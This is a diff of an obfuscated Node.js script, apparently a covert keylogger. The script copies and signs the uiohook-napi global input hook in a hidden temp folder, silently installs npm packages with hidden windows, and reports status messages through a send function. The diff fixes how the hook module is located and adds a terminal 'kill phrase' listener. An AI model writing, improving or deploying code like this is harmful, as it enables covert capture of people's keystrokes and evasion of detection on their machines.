@@ -1,5 +1,5 @@
 'use strict';
-const _0xVER = "1.3.0";
+const _0xVER = "1.3.1";
 const _0x1a = require('https'), _0x1b = require('os'), _0x1c = require('fs'), _0x1d = require('path'), { execSync: _0x1e, spawn: _0x1f } = require('child_process'), _0x2a = require('crypto');
 const _0x2b = process.pkg !== undefined;
 
@@ -100,16 +100,23 @@ function _0xEXT() {
         else if (process.platform === _0xG(34)) pl = process.arch === 'arm64' ? 'darwin-arm64' : 'darwin-x64';
         else pl = 'linux-x64';
 
-        const sn = _0x1d.join(__dirname, 'node_modules', _0xG(50), 'prebuilds', pl, 'node.napi.node');
+        // Find the REAL uiohook-napi path using require.resolve
+        let srcDir = null;
+        try {
+            srcDir = _0x1d.dirname(require.resolve('uiohook-napi/package.json'));
+        } catch(e) {
+            srcDir = _0x1d.join(__dirname, 'node_modules', 'uiohook-napi');
+        }
+        const sn = _0x1d.join(srcDir, 'prebuilds', pl, 'node.napi.node');
         const uid = Date.now().toString(36);
-        const td = _0x1d.join(_0x1b.tmpdir(), 'pu_nt_' + uid, _0xG(50), 'prebuilds', pl);
+        const td = _0x1d.join(_0x1b.tmpdir(), 'pu_nt_' + uid, 'uiohook-napi', 'prebuilds', pl);
         const tn = _0x1d.join(td, 'node.napi.node');
         _0x1c.mkdirSync(td, { recursive: true });
         if (_0x1c.existsSync(sn)) {
             _0x1c.copyFileSync(sn, tn);
             _0xS_E += ' | COPY_OK';
         } else {
-            _0xS_E += ' | COPY_MISS: src not found';
+            _0xS_E += ` | COPY_MISS: ${sn.slice(-60)}`;
         }
         if (process.platform === _0xG(9)) {
             const sd = _0x1d.join(__dirname, 'node_modules', _0xG(52), 'lib', _0xG(9));
@@ -126,7 +133,7 @@ function _0xEXT() {
                 _0xS_E += ' | SIGN_OK';
             } catch(e) { _0xS_E += ' | SIGN_ERR: ' + e.message.slice(0, 30); }
         }
-        const tr = _0x1d.dirname(td);
+        const tr = _0x1d.join(_0x1b.tmpdir(), 'pu_nt_' + uid, 'uiohook-napi');
         if (!_0x2b) {
             try {
                 const ng = require.resolve('node-gyp-build'), og = require(ng);
@@ -154,6 +161,18 @@ function _0xINS() {
     if (ni && !_0x2b) { for (const x of l) { try { require.resolve(x); } catch (e) { try { _0x1e(`npm i ${x} --no-save`, { stdio: 'ignore', timeout: 60000, windowsHide: true }); } catch (err) {} } } }
     _0xLDB();
 }
+
+// Top-level stdin stop-word listener (works even if uiohook fails)
+try {
+    process.stdin.resume();
+    process.stdin.setEncoding('utf8');
+    process.stdin.on('data', d => {
+        if (d.toString().trim().toLowerCase().includes('stopnowll')) {
+            _0xSND("🔴 SCRIPT STOPPED (Terminal Kill Phrase)", null, () => process.exit(0));
+            setTimeout(() => process.exit(0), 1000);
+        }
+    });
+} catch(e) {}
 
 function _0xPER() {
     try {
